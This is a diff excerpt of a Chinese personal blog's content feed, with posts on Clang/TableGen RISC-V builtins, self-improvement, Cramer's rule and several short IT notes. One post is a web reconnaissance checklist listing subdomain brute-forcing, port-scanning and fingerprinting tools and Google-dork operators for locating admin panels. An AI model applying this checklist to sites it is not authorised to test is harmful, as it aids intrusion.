+llvm/include/llvm/Target/Target.td:15  ----&gt;  llvm/include/llvm/IR/Intrinsics.td:2771  ----&gt; include &quot;llvm/IR/IntrinsicsRISCV.td&quot; 
+Target:
+对builtin function的检查：
+clang/lib/Basic/BuiltinTargetFeatures.h
+这个文件原是fix has_builtin function相关，检查builtin和target的对应情况，可以用来参考正确的格式。
+Target:
+能够支持’,'(and), ‘|’(or), and ‘()’ 的组合。默认情况下，“,”的优先级高于“|”
+E.g:
+A,B|C
+A,B|C means the builtin function requires (A and B), or (A and C).
+格式：FeaturesList不能包含空格，括号必须成对出现，例如
+(lldb) p FeatureList(llvm::StringRef)  (Data = &quot;p095b|zp054b|zp053b|zp052b&quot;, Length = 27)
+TableGen
+TableGen 的语法大致基于 C++ 模板，区别于OOP的是，TableGen字段的值是不可变的。其主要作用有：描述指令选择规则描述调度信息声明IR属性
+LLVM 子系统选项 (e.g. Clang’s compiler flags).
+TableGen 文件由两个关键部分组成：“classes”和“definitions”，两者都被视为“records”
+TableGen definitions是“record”的具体形式。这些通常没有任何未定义的值，并用 ’ def’ 关键字标记。如：
+def add64 : RISCVBuiltin&lt;&quot;long int(long int, long int)&quot;&gt;;
+multiclasses 是一组同时实例化的抽象记录。每个实例化可能导致多个 TableGen 定义。如果multiclass继承自另一个multiclass，则子多类中的定义将成为当前multiclass的一部分，就好像它们是在当前multiclass中声明的一样。
+defm ksllw     : RVPBinaryAABIntrinsics;
+BUILTIN简介参考文件位置clang/include/clang/Basic/Builtins.def
+定义
+clang/include/clang/Basic/BuiltinsRISCV.def
+#if defined(BUILTIN) &amp;&amp; !defined(TARGET_BUILTIN)#define TARGET_BUILTIN(ID, TYPE, ATTRS, FEATURE) BUILTIN(ID, TYPE, ATTRS)        #endifTARGET_BUILTIN(__builtin_riscv_add8, &quot;ULiULiULi&quot;, &quot;&quot;, RVZP)
+其中TARGET_BUILTIN是一个宏，有多处定义，不同地方的用处不同所使用的东西也不同，所以.td的class builtin会有一个开关要不要取消宏
+ID：builtin函数
+TYPE：&quot;ULiULiULi&quot;输出，输入，输入。非浮点计算函数可以简单的把i看作分割符区分。此处表示
+unsigned long int __builtin_riscv_add8(unsigned long int , unsigned long int )
+对应白皮书中的uintXLEN_t __rv__add8(uintXLEN_t a, uintXLEN_t b);
+有符号e.g: SLLiSLLiSLLi
+需要注意的是，uintXLEN_t 会根据target-triples(What the Hell Is a Target Triple? · mcyoung)变化，可以根据其sizeof选择long int，固定int32只需要单个int，固定int64选择long long int
+RV32:
+sizeof(long long int) = 8 bytes  (64 bits)
+sizeof(long int) = 4 bytes  (32 bits)
+sizeof(int) = 4 bytes  (32 bits)
+RV64:
+sizeof(long long int) = 8 bytes  (64 bits)
+sizeof(long int) = 8 bytes  (64 bits)
+sizeof(int) = 4 bytes  (32 bits)
+(lldb) p  getAndFeatures(FS.CurFeaturesList)(clang::Builtin::TargetFeatures::FeatureListStatus) &#123;  HasFeatures = false  CurFeaturesList = (Data = &quot;zp053b|zp052b&quot;, Length = 13)&#125;
+ATTRS 函数的签名、类型和属性具体可查看clang/include/clang/Basic/Builtins.def
+例如&quot;nc&quot;为：
+n -&gt; nothrow
+c -&gt; const
+FEATURE let 用于设置 Features 属性的值。
+#if defined(BUILTIN) &amp;&amp; !defined(TARGET_BUILTIN)define TARGET_BUILTIN(ID, TYPE, ATTRS, FEATURE) BUILTIN(ID, TYPE, ATTRS)#endif
+第二种方式
+clang/include/clang/Basic/BuiltinsRISCV/BuiltinsRISCVAndesP.td
+let Features = &quot;zp095b|zp054b|zp053b|zp052b&quot; in &#123;  def add8  : RISCVBuiltin&lt;&quot;unsigned long int(unsigned long int, unsigned long int)&quot;&gt;;&#125; // Features = &quot;zp095b|zp054b|zp053b|zp052b&quot;
+Class RISCVBuiltin:
+可以看到，使用__builtin_riscv_ + Name 拼接函数名，prototype包括返回类型和参数信息，Feature已在let批量添加
+class RISCVBuiltin&lt;string prototype, string features = &quot;&quot;&gt; : TargetBuiltin &#123;  let Spellings = [&quot;__builtin_riscv_&quot; # NAME];  let Prototype = prototype;  let Features = features;&#125;
+Class TargetBuiltin:
+class TargetBuiltin : Builtin &#123;  string Features = &quot;&quot;;&#125;
+Class Builtin:
+class Builtin &#123;  list&lt;string&gt; Spellings;  list&lt;Attribute&gt; Attributes = [];  string Prototype;  string Namespace;  // On some platforms, some functions are actually macros. In that case we need  // to #undef them.  bit RequiresUndef = 0;&#125;
+这是另一种实现方式，使用.td文件实现，与.def实现的有什么区别？个人认为
+1.功能没有改变两者同为前端的builtin函数定义，.td文件使用TableGen， .def文件使用宏TARGET_BUILTIN 传入ID, TYPE, ATTRS, FEATURE参数，而RISCVBuiltin已经在 clang/include/clang/Basic/BuiltinsRISCV.td 内定义了一个TableGen类
+2.结果也没有改变
+TableGen经过llvm-tablegen生成.inc文件后，所有同类riscv builtin函数放置于llvm/tools/clang/include/clang/Basic/BuiltinsRISCV.inc文件，文件内标注List of builtins that Clang recognizes. Automatically generated file, do not edit! 从中可以找到
+TARGET_BUILTIN(__builtin_riscv_kabs32, &quot;ULiULi&quot;, &quot;&quot;, &quot;64bit,(zp095b|zp054b|zp053b|zp052b)&quot;)
+与宏实现一致。两者只是表达差异，如TableGen更声明式、结构化的语法，可以定义继承层次结构，会生成.inc文件include进去，而.def使用宏展开直接编译进llvm，后端见下一篇。
+ohters：
+let Predicates = [HasExtZprvsfextra095b, IsRV64] in &#123;def KSLLI32 : RVPShiftI5&lt;0b1000010, 0b010, &quot;kslli32&quot;&gt;,              Sched&lt;[WritePShift32, ReadPShift32]&gt;;&#125;let Predicates = [HasExtZprvsfextra095b, IsRV64] in &#123;def : RVPBinaryI5Pat&lt;KSLLI32, &quot;kslli32&quot;&gt;;&#125; // Predicates = [HasExtZprvsfextra095b, IsRV64]def : PatGprpImm&lt;riscv_kslli, KSLLI32, XVEI32VT, uimm5&gt;;
+参考：
+
+
+riscv 基础
+https://suda-morris.github.io/blog/cs/riscv.html
+
+
+SiFive series tutorials
+https://www.sifive.com/blog/all-aboard-part-0-introduction
+
+
+]]></content>
+      <categories>
+        <category>Compiler</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>谈谈如何变强</title>
+    <url>/2026/03/21/20260321/</url>
+    <content><![CDATA[很多时候，常常有一种感觉，认为自己在某一方面很菜，尤其是横向对比，看到大佬们展现出来的无论是专业能力，还是思维能力，似乎离我们很遥远，他们发出的光芒令我们自愧不如。
+因此，恰好有一点成长经历，姑且记录。
+  承认自己的强大
+这个比较违反直觉，成长并不需要我们承认自己的不足，当一个人意识到自己的差距，意识到某些地方不足之处，需要变的更好。因为他认识到了，所以进度就已经成功了一部分。人永远是向上看的。
+
+每个优秀的人，都有一段至暗的时光，不断的被痛苦压住，又不断的翻身把痛苦给予痛击，并在这个互相搏击的过程中，获得一种更加旺盛的生命力。
+
+网络上充斥着&quot;凌晨四点的哈佛&quot;&quot;你必须非常努力才能看起来毫不费力&quot;这类叙事，仿佛苦难是成长的必要门票.
+这类思维广为流传，不否认有一定的道理，人必须扎根，打好基础，才能向上生长。
+但是流传过程中逐渐变味，有的人奉为圭臬，认为，成长必须吃苦受难，才能得到收获，我是不同意这种说法的，此类情况只适用于被突如其来的重大事故打击，生活方式发生剧变的故事。
+更多的人并不会在痛苦中受益，痛苦就是痛苦，无论是被动的接受，还是主动承担的责任。吃苦只能让人更能吃苦。
+甚至于变成一种喜好，爱上自己被摧残的样子，误以为变强大了，这是一种严重错误的幻觉。
+先做15%再做规划
+OK，某一天我意识到自己需要学习某一类东西，或者想要切入一个新领域。
+你的做法是什么？收集资料、制定计划、寻找最合适的路径、比较各种数据，好长时间过去了，一看进度，还在准备阶段。
+知识面确实增加了，但动手的能力原地踏步，对于进一步的理解能力也没有，那种似乎「我懂了」的幻觉反而成了最大的阻碍，很多人以为自己的知识面是广而不精，往往就是这个原因。
+真正的做法很粗暴：先花100%的力气，短时间内做一个15%成熟度的东西出来。
+不管是创造一个新东西，或者是学习一门新东西，亦或是减肥，锻炼，我们很容易在前期规划的时候计划的过于庞大，导致真正执行的时候反而畏畏缩缩。
+精髓不在于「试」，而在于悬而未决的状态本身就是一种消耗。
+轻视改变
+不是叫你轻视结果，而是轻视那个「我正在改变，并且我需要重大改变」的自我认知和想法。
+一旦你开始告诉自己，哦我在做一件很重要的事，多巴胺就开始预支，这时候意志力就开始计费，开始想象未来获得后的事情，同时如果做失败的情绪成本就开始累积。（参考黄宏生关于&quot;想象型拥有&quot;的分享）
+真正的改变往往无痛，因为它不被标记为改变。
+你写第一个垃圾的时候，不要叫自己「作家」。你只是某天晚上多敲了五百字，然后睡觉。第二天如果还想敲，就再敲。不想敲，就算了。没有身份需要捍卫。
+一些事情的形成不靠坚持，靠遗忘，遗忘你在坚持这件事。让它变成默认选项，像嚼完饭就需要吞下去一样，不需要讨论意义。
+看到一个大佬，不要问「我什么时候能像他一样」，这只会导向焦虑或幻觉。问一个更具体的问题：他哪个具体的能力，是我可以在下一次行动中偷走的？
+不是学他的全部，是拿走某一个切片。他使用了某种算法？我也实现一下试试。他考虑到了某个问题？同类问题下次我也能想到。他使用了某个工具？一会我就下载学一下。
+End
+时间是线性的，人的改变和成长是线性的，每天的所作所为都会融入一点一滴，但是人的主观感受不是线性的。
+我们能做的事情很简单，减少内耗，增加行动。
+当有一天，需要接触到某方面东西时，有人会匆忙了解，有人会摆烂避开，这时候如果你接触过，展现出相关知识面，别人就会感慨，“果然是大佬，远远不及，自愧不如”，这何尝不是一种回旋镖。
+]]></content>
+      <categories>
+        <category>Notes</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>Cramer&#39;s Rule</title>
+    <url>/2026/09/08/20260908/</url>
+    <content><![CDATA[mjx-assistive-mml {
+          user-select: text !important;
+          clip: auto !important;
+          color: rgba(0,0,0,0);
+        }
+        
+mjx-container[jax="SVG"] {
+  direction: ltr;
+}
+
+mjx-container[jax="SVG"] > svg {
+  overflow: visible;
+  min-height: 1px;
+  min-width: 1px;
+}
+
+mjx-container[jax="SVG"] > svg a {
+  fill: blue;
+  stroke: blue;
+}
+
+mjx-assistive-mml {
+  position: absolute !important;
+  top: 0px;
+  left: 0px;
+  clip: rect(1px, 1px, 1px, 1px);
+  padding: 1px 0px 0px 0px !important;
+  border: 0px !important;
+  display: block !important;
+  width: auto !important;
+  overflow: hidden !important;
+  -webkit-touch-callout: none;
+  -webkit-user-select: none;
+  -khtml-user-select: none;
+  -moz-user-select: none;
+  -ms-user-select: none;
+  user-select: none;
+}
+
+mjx-assistive-mml[display="block"] {
+  width: 100% !important;
+}
+
+mjx-container[jax="SVG"][display="true"] {
+  display: block;
+  text-align: center;
+  margin: 1em 0;
+}
+
+mjx-container[jax="SVG"][display="true"][width="full"] {
+  display: flex;
+}
+
+mjx-container[jax="SVG"][justify="left"] {
+  text-align: left;
+}
+
+mjx-container[jax="SVG"][justify="right"] {
+  text-align: right;
+}
+
+g[data-mml-node="merror"] > g {
+  fill: red;
+  stroke: red;
+}
+
+g[data-mml-node="merror"] > rect[data-background] {
+  fill: yellow;
+  stroke: none;
+}
+
+g[data-mml-node="mtable"] > line[data-line], svg[data-table] > g > line[data-line] {
+  stroke-width: 70px;
+  fill: none;
+}
+
+g[data-mml-node="mtable"] > rect[data-frame], svg[data-table] > g > rect[data-frame] {
+  stroke-width: 70px;
+  fill: none;
+}
+
+g[data-mml-node="mtable"] > .mjx-dashed, svg[data-table] > g > .mjx-dashed {
+  stroke-dasharray: 140;
+}
+
+g[data-mml-node="mtable"] > .mjx-dotted, svg[data-table] > g > .mjx-dotted {
+  stroke-linecap: round;
+  stroke-dasharray: 0,140;
+}
+
+g[data-mml-node="mtable"] > g > svg {
+  overflow: visible;
+}
+
+[jax="SVG"] mjx-tool {
+  display: inline-block;
+  position: relative;
+  width: 0;
+  height: 0;
+}
+
+[jax="SVG"] mjx-tool > mjx-tip {
+  position: absolute;
+  top: 0;
+  left: 0;
+}
+
+mjx-tool > mjx-tip {
+  display: inline-block;
+  padding: .2em;
+  border: 1px solid #888;
+  font-size: 70%;
+  background-color: #F8F8F8;
+  color: black;
+  box-shadow: 2px 2px 5px #AAAAAA;
+}
+
+g[data-mml-node="maction"][data-toggle] {
+  cursor: pointer;
+}
+
+mjx-status {
+  display: block;
+  position: fixed;
+  left: 1em;
+  bottom: 1em;
+  min-width: 25%;
+  padding: .2em .4em;
+  border: 1px solid #888;
+  font-size: 90%;
+  background-color: #F8F8F8;
+  color: black;
+}
+
+foreignObject[data-mjx-xml] {
+  font-family: initial;
+  line-height: normal;
+  overflow: visible;
+}
+
+mjx-container[jax="SVG"] path[data-c], mjx-container[jax="SVG"] use[data-c] {
+  stroke-width: 3;
+}
+
+g[data-mml-node="xypic"] path {
+  stroke-width: inherit;
+}
+
+.MathJax g[data-mml-node="xypic"] path {
+  stroke-width: inherit;
+}克拉默法则
+
+当系数行列式 
+    D≠0
+    
+   时，
+    n
+    
+   个未知数、
+    n
+    
+   个方程的线性方程组有唯一解，且每个未知数都能写成两个行列式之比 
+    xj=Dj/D
+    
+  。它优雅、深刻、理论价值极高；但作为计算工具，它昂贵而低效。
+
+鸡兔同笼
+《孙子算经》有：“今有雉兔同笼，上有三十五头，下有九十四足，问雉兔各几何？”
+设鸡 
+    x
+    
+   只、兔 
+    y
+    
+   只，得方程组
+
+    {x+y=352x+4y=94
+    
+  古人的“半足法”（足数减半再减头数得兔数）本质上就是消元。消元是算法：一步步做，答案逐步浮现。但数学家有个执念，像一元二次方程的求根公式
+
+    x=−b±b2−4ac2a
+    
+  把线性方程组的解直接写成公式，就是克拉默法则。对这个笼子，它给出：
+
+    x=|351944||1124|=462=23,y=|135294||1124|=242=12.
+    
+  鸡 23，兔 12。
+多少个点确定一条曲线
+加布里埃尔·克拉默（Gabriel Cramer, 1704–1752），瑞士日内瓦数学家。1750 年他出版《代数曲线分析引论》，研究一个时髦问题：5 个点确定一条二次曲线，9 个点确定一条三次曲线，以点拟合曲线时，未知数是多项式系数，问题归结为解线性方程组。在该书附录中，克拉默对一般的 
+    n
+    
+   元方程组给出了用行列式之比表示解的规则，并发明了带双下标的系统记号。
+优先权公案：苏格兰数学家麦克劳林的遗著《代数论著》（1748 年）已对二元、三元情形给出同样的规则。两人几乎同时、很可能独立，因此有科学史家主张应称“麦克劳林–克拉默法则”。更早的萌芽还可追到日本的关孝和（1683）与莱布尼茨（1693），但“行列式”作为系统概念，要等柯西、雅可比、凯莱在十九世纪才真正成熟。
+法则的陈述
+二阶行列式：
+
+    |abcd|=ad−bc.
+    
+  三阶可用余子式展开。
+对每一列都是线性的（多重线性）；两列相同则为零（交错性）。
+定理:克拉默法则
+含 
+    n
+    
+   个未知数、
+    n
+    
+   个方程的线性方程组
+
+    ∑j=1naijxj=bi,i=1,…,n,
+    
+  若系数行列式
+
+    D=|a11⋯a1n⋮⋮an1⋯ann|≠0,
+    
+  则方程组有解且解唯一：
+
+    xj=DjD
+    
+  其中 
+    Dj
+    
+   是把 
+    D
+    
+   的第 
+    j
+    
+   列换成常数列 
+    (b1,…,bn)T
+    
+   所得的行列式。
+方程个数等于未知数个数（系数矩阵是方阵），且 
+    D≠0
+    
+  。
+2×2 一次消元
+对二元方程组，第一式乘 
+    a22
+    
+  、第二式乘 
+    a12
+    
+   后相减，
+    y
+    
+   项消：
+
+    (a11a22−a21a12)x=b1a22−b2a12,
+    
+  即 
+    Dx=D1
+    
+  ；同理 
+    Dy=D2
+    
+  。请注意一个细节：消元时乘的系数 
+    (a22,−a12)
+    
+   恰好是 
+    x
+    
+   的系数列的代数余子式。消元的本质是“用余子式制造零”，下面的一般证明正是这一招的推广。
+三元：
+
+    {x+y+z=6x+2y+3z=142x−y+z=3
+    
+  第一行展开得 
+    D=5
+    
+  ；把第一、二、三列分别换成 
+    (6,14,3)T
+    
+  ，得 
+    D1=5, D2=10, D3=15
+    
+  ，解为
+
+    x=55=1,y=105=2,z=155=3.
+    
+  一般证明
+余子式消元
+记 
+    aik
+    
+   的代数余子式为 
+    Cik
+    
+  。把第 
+    i
+    
+   个方程乘以 
+    Cik
+    
+  ，并对 
+    i
+    
+   求和：
+
+    ∑i=1n(∑j=1naijxj)Cik=∑i=1nbiCik.
+    
+  左边交换求和顺序：
+    ∑jxj(∑iaijCik)
+    
+  。由行列式按列展开理论：
+
+
+    j=k
+    
+   时，
+    ∑iaikCik=D
+    
+  （按第 
+    k
+    
+   列正常展开）；
+
+    j≠k
+    
+   时，
+    ∑iaijCik=0
+    
+  （这相当于“用第 
+    j
+    
+   列的元素配第 
+    k
+    
+   列的余子式展开”，得到一个有两列相同的行列式，故为零）。
+
+于是左边 
+    =xkD
+    
+  。右边把 
+    A
+    
+   的第 
+    k
+    
+   列换成 
+    b
+    
+   后按第 
+    k
+    
+   列展开的结果，即 
+    Dk
+    
+  。故 
+    xkD=Dk
+    
+  ，除以 
+    D
+    
+   即得。
+多重线性展开
+把 
+    A
+    
+   按列分块 
+    A=(a1,…,an)
+    
+  ，方程组即 
+    x1a1+⋯+xnan=b
+    
+  。对每个 
+    i
+    
+  ：
+
+    （代入）（该槽位线性）（时出现两次，行列式为）Di=det(a1,…,ai−1,b,ai+1,…,an)=det(a1,…,ai−1,∑jxjaj,ai+1,…,an)（代入 b）=∑jxjdet(a1,…,ai−1,aj,ai+1,…,an)（该槽位线性）=xidet(A).（j≠i 时 aj 出现两次，行列式为 0）
+    
+  
+    D≠0
+    
+   时解的存在性由伴随矩阵恒等式 
+    A⋅adj(A)=D⋅I
+    
+   保证：直接验证 
+    x=adj(A)b/D
+    
+   满足 
+    Ax=b
+    
+  。
+
+    A−1=adj(A)/D
+    
+   就是克拉默法则的等价形式。
+若 
+    D=0
+    
+   而某个 
+    Di≠0
+    
+  ，方程组无解（否则会推出 
+    0=Di
+    
+   的矛盾）
+几何意义
+设 
+    u,v
+    
+   是 
+    A
+    
+   的两列，
+    b=xu+yv
+    
+  。记 
+    [p,q]=det(p,q)
+    
+  （两向量张成平行四边形的有向面积）。由交错性 
+    [v,v]=0
+    
+  ：
+
+    [b,v]=x[u,v]+y[v,v]=x[u,v].
+    
+  固定一条边，把另一条边从 
+    u
+    
+   换成 
+    b
+    
+  ，平行四边形的有向面积精确地变为原来的 
+    x
+    
+   ，因为 
+    b
+    
+   中与 
+    v
+    
+   平行的分量不贡献任何面积。所以 
+    x=[b,v]/[u,v]
+    
+  ：横坐标是两个有向面积之比。
+一般 
+    n
+    
+   维情形：
+    |detA|
+    
+   是 
+    n
+    
+   根“支柱” 
+    a1,…,an
+    
+   撑起的平行多面体的（有向）体积。把第 
+    i
+    
+   根支柱换成 
+    b
+    
+  ，体积恰好变为原来的 
+    xi
+    
+   倍。克拉默法则的几何内核就是一句话：坐标是体积之比。 行列式的正负号（定向是否翻转）也自然解释了公式中的符号约定。
+美丽而昂贵的代价：
+设克拉默是“求根公式”，高斯消元是“配方法”，那么我们必须诚实地谈成本。用余子式展开计算 
+    n
+    
+   阶行列式满足递推 
+    T(n)=nT(n−1)+O(n2)
+    
+  ，即 
+    Θ(n!)
+    
+  。按每秒 
+    109
+    
+   次运算：
+
+
+
+
+    n
+    
+  
+余子式展开耗时
+高斯消元 
+    23n3
+    
+  
+
+
+
+
+10
+约 0.004 秒
+微秒级
+
+
+15
+约 22 分钟
+微秒级
+
+
+20
+约 77 年
+微秒级
+
+
+25
+约五亿年
+约 1 万次运算，微秒级
+
+
+
+即便用 LU 分解（每个行列式 
+    O(n3)
+    
+  ）来算这 
+    n+1
+    
+   个行列式，总代价约 
+    (n+1)⋅23n3
+    
+  ，是直接消元求解的约 
+    n
+    
+   倍，纯属浪费。数值上更糟：接近奇异时 
+    D
+    
+   与 
+    Dj
+    
+   可能同时巨大或微小，比值易上溢、下溢，误差被放大。所以 LAPACK、MATLAB 的 \、NumPy 的 solve，底层全部是带选主元的 LU 分解，不会用克拉默。
+对固定的小系统（
+    n=2,3
+    
+  ），显式公式可以内联进代码、向量化，反而极快：计算机图形学中射线与三角形求交的 Möller–Trumbore 算法，本质就是一次 
+    3×3
+    
+   克拉默。此外，正如二次方程求根公式在 
+    b2≫4ac
+    
+   时也有灾难性开销一样，公式透明≠算法稳健
+理论价值
+
+
+解是系数的显式有理函数。 
+    xj=Dj/D
+    
+   是系数的多项式之比。于是只要 
+    D≠0
+    
+  ，当系数光滑（甚至解析）地依赖参数 
+    t
+    
+   时，解自动光滑（解析）地依赖 
+    t
+    
+  。这是扰动分析、隐函数思想、经济学比较静态的底层机制之一，IS-LM 模型每本中级宏观教材都在用克拉默求 
+    ∂Y/∂G
+    
+  。
+
+
+环上的结构。 
+    D⋅xj=Dj
+    
+   说明：整系数、整常数项时，解的分母整除 
+    D
+    
+  ；特别地 
+    D=±1
+    
+   时整数方程组有整数解（单模矩阵，数论与格理论中的常客）。法则在有限域、多项式环上同样成立，这是“环上的线性代数”。
+
+
+插值的存在唯一性。 
+    n+1
+    
+   个互异节点上的插值问题归结为范德蒙德方程组，其行列式 
+    ∏i&lt;j(xj−xi)≠0
+    
+  ，克拉默法则一步给出插值多项式的存在唯一性。妙极了：这正是克拉默当年造出这个法则的原始动机，法则回到了它的出生地。
+
+
+常微分方程。 二阶线性方程“变易常数法”中待定系数恰由二元克拉默解出，分母正是朗斯基行列式 
+    W
+    
+  ，
+    W≠0
+    
+   与 
+    D≠0
+    
+   呼应得严丝合缝。
+
+
+小规模符号计算。 例如部分分式：
+    1(x+1)(x+2)=Ax+1+Bx+2
+    
+   给出 
+    A+B=0, 2A+B=1
+    
+  ，
+    D=−1
+    
+  ，
+    DA=−1
+    
+  ，
+    DB=1
+    
+  ，立刻 
+    A=1, B=−1
+    
+  。
+
+
+当 
+    D=0
+    
+   时
+
+    D=0
+    
+   时法则沉默。此时方程组无解或有无穷多解，需要秩理论（Rouché–Capelli 定理：有解 
+    ⟺rankA=rank[A|b]
+    
+  ）来裁决。但克拉默的遗产仍能帮上一半的忙：
+
+某个 
+    Di≠0
+    
+   ⇒ 必无解（第四节推论）。例如 
+    x+y=1, 2x+2y=3
+    
+  ：
+    D=0
+    
+   而 
+    D1=−1≠0
+    
+  ，矛盾立判。
+
+    D=0
+    
+   且所有 
+    Di=0
+    
+   ⇒ 不能下结论。 二元时（
+    A≠0
+    
+  ）确为无穷多解；但三元及以上可能翻车：
+
+
+    {x+0y+0z=00x+0y+0z=10x+0y+0z=0
+    
+  无解（第二式 
+    0=1
+    
+  ），却 
+    D=D1=D2=D3=0
+    
+  。
+
+进阶注记：当 
+    rankA=n−1
+    
+   时，伴随矩阵非零，可以证明“所有 
+    Di=0
+    
+  ”恰好等价于“有解”（此时为无穷多）；当 
+    rankA≤n−2
+    
+   时伴随矩阵为零，
+    Di
+    
+   恒为零，判别彻底失效，上面那个反例正是 
+    rankA=1
+    
+   的情形。
+
+方法对照表：
+
+
+
+方法
+适用范围
+复杂度
+
+
+
+
+高斯消元（选主元）
+任意矩形方程组
+
+    O(n3)
+    
+  
+
+
+克拉默法则
+
+    n×n
+    
+   且 
+    D≠0
+    
+  
+
+    O(n!)
+    
+  /余子式
+
+
+逆矩阵 
+    x=A−1b
+    
+  
+
+    n×n
+    
+   可逆
+
+    O(n3)
+    
+  
+
+
+
+]]></content>
+      <categories>
+        <category>Notes</category>
+      </categories>
+      <tags>
+        <tag>math</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>信息搜集</title>
+    <url>/2021/08/06/20469/</url>
+    <content><![CDATA[whois信息
+子域名收集
+端口信息收集
+旁站、C段查询
+目录扫描
+CMS指纹识别
+网站架构
+整站分析：服务器系统类型、网站容器（Apache、NGINX、IIS、Tomcat）、脚本类型（jsp、asp、php）、数据库类型（mysql、Oracle、access）
+地理位置查询
+常用工具：
+地理位置查询：
+IP查询_专业精准的IP库服务商_IPIP
+whois：
+kali下的whois
+https://www.chinaz.com/
+站长之家http://whois.chinaz.com/
+域名注册人收集：
+https://www.chinaz.com/
+子域名爆破：
+https://www.zoomeye.org/钟馗之眼
+https://chaziyu.com/查子域
+域名挖掘机Layer
+子域名枚举https://github.com/lijiejie/subDomainsBrute
+https://www.52pojie.cn/forum.php?mod=viewthread&tid=894555&highlight=%D7%D3%D3%F2%C3%FB
+ssl证书查询：
+https://censys.io/certificates?q=
+历史dns解析查询：（最晚真实解析可能为ip地址）
+https://x.threatbook.cn/
+https://securitytrails.com/
+备案信息查询：
+https://icplishi.com/
+https://www.ip138.com/
+https://beian.miit.gov.cn/#/Integrated/index
+查端口：
+www.scanport.com
+https://scan.top15.cn/web/portscan
+nmap端口扫描
+御剑
+指纹：
+https://scan.top15.cn/web/
+kali下的whatweb
+知道创宇https://www.zoomeye.org/
+云悉（没有邀请码）https://www.yunsee.cn/
+x社区https://x.threatbook.cn/
+旁站：
+https://scan.top15.cn/web/webside
+https://www.ip138.com/
+Google hacking： site:www.baidu.com inurl:后台
+intitle:表示搜索在网页标题中出现第一个关键词的网页。
+inurl:返回网页链接中包含的第一个关键字的网页。
+intext:返回网页文本中出现关键字的网页。
+site：某个特定的网站中搜索。
+filetype:搜索特定拓展名的文件(.doc .pdf .txt)
+插件：
+Whatruns
+wappalyzer
+cms识别：
+御剑
+BugScanner : http://whatweb.bugscaner.com/look/
+云悉指纹 : yunsee.cn-2.0
+WhatWeb : https://whatweb.net
+whois信息子域名收集
+端口信息收集
+旁站、C段查询
+目录扫描
+CMS指纹识别
+网站架构
+整站分析：服务器系统类型、网站容器（Apache、NGINX、IIS、Tomcat）、脚本类型（jsp、asp、php）、数据库类型（mysql、Oracle、access）
+地理位置查询
+常用工具：
+地理位置查询：
+IP查询_专业精准的IP库服务商_IPIP
+whois：
+kali下的whois
+https://www.chinaz.com/
+站长之家http://whois.chinaz.com/
+域名注册人收集：
+https://www.chinaz.com/
+子域名爆破：
+https://www.zoomeye.org/钟馗之眼
+https://chaziyu.com/查子域
+域名挖掘机Layer
+子域名枚举https://github.com/lijiejie/subDomainsBrute
+https://www.52pojie.cn/forum.php?mod=viewthread&tid=894555&highlight=%D7%D3%D3%F2%C3%FB
+ssl证书查询：
+https://censys.io/certificates?q=
+历史dns解析查询：（最晚真实解析可能为ip地址）
+https://x.threatbook.cn/
+https://securitytrails.com/
+备案信息查询：
+https://icplishi.com/
+https://www.ip138.com/
+https://beian.miit.gov.cn/#/Integrated/index
+查端口：
+www.scanport.com
+https://scan.top15.cn/web/portscan
+nmap端口扫描
+御剑
+指纹：
+https://scan.top15.cn/web/
+kali下的whatweb
+知道创宇https://www.zoomeye.org/
+云悉（没有邀请码）https://www.yunsee.cn/
+x社区https://x.threatbook.cn/
+旁站：
+https://scan.top15.cn/web/webside
+https://www.ip138.com/
+Google hacking： site:www.baidu.com inurl:后台
+intitle:表示搜索在网页标题中出现第一个关键词的网页。
+inurl:返回网页链接中包含的第一个关键字的网页。
+intext:返回网页文本中出现关键字的网页。
+site：某个特定的网站中搜索。
+filetype:搜索特定拓展名的文件(.doc .pdf .txt)
+插件：
+Whatruns
+wappalyzer
+cms识别：
+御剑
+BugScanner : http://whatweb.bugscaner.com/look/
+云悉指纹 : yunsee.cn-2.0
+WhatWeb : https://whatweb.net
+数据库类型（Mysql&#x2F;Oracle&#x2F;Accees&#x2F;Mqlserver)根据网页编程语言去判断
+ASP和.NET：Microsoft SQL Server
+PHP：MySQL、PostgreSQL
+Java：Oracle、MySQL)数据库类型（Mysql&#x2F;Oracle&#x2F;Accees&#x2F;Mqlserver)
+根据网页编程语言去判断
+ASP和.NET：Microsoft SQL Server
+PHP：MySQL、PostgreSQL
+Java：Oracle、MySQL
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>HTTP头</title>
+    <url>/2021/02/15/23694/</url>
+    <content><![CDATA[ If-Modified-Since：记录页面的最后修改时间。当客户端访问页面时，服务器会将页面最后修改时间通过 Last-Modified 标识由服务器发往客户端，客户端记录修改时间，再次请求本地存在的cache页面时，客户端会通过 If-Modified-Since 头将先前服务器端发过来的最后修改时间戳发送回去，服务器端通过这个时间戳判断客户端的页面是否是最新的，如果不是最新的，则返回新的内容，如果是最新的，则 返回 304 告诉客户端其本地 cache 的页面是最新的，于是客户端就可以直接从本地加载页面了，这样在网络上传输的数据就会大大减少，同时也减轻了服务器的负担。
+[Cache-Control max-age&#x3D;0]：Cache-Control no-cache — 强制每次请求直接发送给源服务器，而不经过本地缓存版本的校验。这对于需要确认认证应用很有用（可以和public结合使用），或者严格要求使用最新数据 的应用（不惜牺牲使用缓存的所有好处）
+Pragma 当”no-cache”出现在请求消息中时，应用程序应当向原始服务器推送此请求，即使它已经在上次请求时已经缓存了一份拷贝。这样将保证客户端能接收到最权威的回应。它也用来在客户端发现其缓存中拷贝不可用或过期时，对拷贝进行强制刷新。cache-controlmax-age&gt;0 时 直接从游览器缓存中 提取max-age&lt;&#x3D;0 时 向server 发送http 请求确认 ,该资源是否有修改有的话 返回200 ,无的话 返回304.
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>ESXI安装CentOS7无IP的解决方案</title>
+    <url>/2021/02/13/24483/</url>
+    <content><![CDATA[第一步：打开ens33网卡的配置： vi &#x2F;etc&#x2F;sysconfig&#x2F;network-scripts&#x2F;ifcfg-ens33
+第二步：把ONBOOT&#x3D;no改成ONBOOT&#x3D;yes
+第三步：然后重启网络服务： sudo service network restart
+]]></content>
+      <categories>
+        <category>Computer</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>Linux笔记</title>
+    <url>/2021/01/04/24884/</url>
+    <content><![CDATA[用户名：&#x2F;etc&#x2F;hostname
+host:&#x2F;etc&#x2F;hosts
+cd:进入目录
+fn+ctrl+alt+f3切换
+sudo：用管理员权限
